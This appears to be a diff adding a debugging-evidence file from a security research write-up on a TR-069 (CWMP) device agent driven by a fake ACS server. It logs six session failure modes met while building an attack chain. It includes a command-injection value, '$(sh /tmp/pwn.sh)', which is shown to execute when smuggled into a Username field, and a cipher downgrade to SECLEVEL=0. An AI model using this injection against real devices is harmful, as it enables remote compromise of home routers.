@@ -1,0 +1,59 @@
+# evidence/05-session-failures.txt
+# The debugging trail - each failure mode below was hit live and forced out
+# one of the seven session requirements (see findings/). Kept verbatim
+# because each line cost a full reproduction cycle and they are the most
+# useful part of the record for anyone re-running the chain.
+
+## 1. Pipelined responses (all four at once) - REJECTED
+#    The fake ACS sent InformResponse+SPV+SPV+204 as one reply to the first
+#    POST. The agent took response 1, then failed:
+2026-12-11 11:26:49 LOG_ERR cwmpSession.c :1695:
+  cwmpSession: Post to ACS failed, Status = 3 error: illegal http response or read failure
+
+## 2. openssl s_server fed from a file - HALF-CLOSE RACE
+#    `openssl s_server -quiet ... < stream.bin` sends the stream on connect
+#    and then FINs (stdin EOF). The FIN arrives while the agent is still
+#    POSTing; the agent reads EOF mid-request. Packet capture of the failure
+#    (tcpdump -i any port 8443, SLL linktype):
+t+1.000  192.168.31.1:42838 -> 192.168.31.1:8443    124  TLS-HS ClientHello
+t+1.000  192.168.31.1:8443 -> 192.168.31.1:42838   2201  TLS-APP        <- stream sent
+t+1.000  192.168.31.1:8443 -> 192.168.31.1:42838      0  FIN            <- premature EOF
+t+1.000  192.168.31.1:42838 -> 192.168.31.1:8443   2153  TLS-APP        <- the Inform POST
+#    Same failure text as (1): "illegal http response or read failure".
+
+## 3. Python/OpenSSL 3.x ACS - NO_SHARED_CIPHER
+#    The agent's TLS client only offers RSA key-exchange (kRSA) suites;
+#    OpenSSL 3.x disables them at the default security level:
+ERR SSLError(1, '[SSL: NO_SHARED_CIPHER] no shared cipher (_ssl.c:1010)')
+#    Fix: ctx.set_ciphers("ALL:@SECLEVEL=0"). The on-device OpenSSL 1.1.1
+#    s_server accepted kRSA natively - which is why the on-device variant
+#    ever worked at all.
+
+## 4. Long Username injection values - SILENTLY REJECTED
+#    An 87-character payload value in the SPV:
+[11:12:23] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2096B
+[11:12:23] RESPONSE 1: 538B
+[11:12:23] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[11:12:23] RESPONSE 2: 792B      <- the SPV with the long value
+[11:12:23] client closed early   <- the agent aborts the session, applies NOTHING
+#    This repeated on every retry (~12 s cycle) with zero error log lines.
+#    A 16-character value ("$(sh /tmp/pwn.sh)") is accepted and executed
+#    (evidence/01/02). No error is ever printed for the rejection - the only
+#    observable is the early session close.
+
+## 5. Registered session profile - ONE-METHOD LIMIT
+#    With /etc/keep/cpestate.xml present, the small event informs (2096B)
+#    abort after one ACS method. The full queue applies only in the
+#    bootstrap profile (state file wiped):
+[11:21:08] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2095B
+[11:21:08] RESPONSE 1: 538B
+[11:21:09] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[11:21:09] RESPONSE 2: 722B
+[11:21:09] client closed early          <- registered profile: session ends here
+
+## 6. Pending Download not dequeued mid-session
+#    A Download response received during a session is persisted but NOT
+#    started in that session (registered profile). It is dequeued and
+#    started at the NEXT agent start (evidence/04, 11:17:15 lines), or
+#    processed in-session when delivered in the bootstrap profile
+#    (evidence/01/02, 11:24:49 lines).
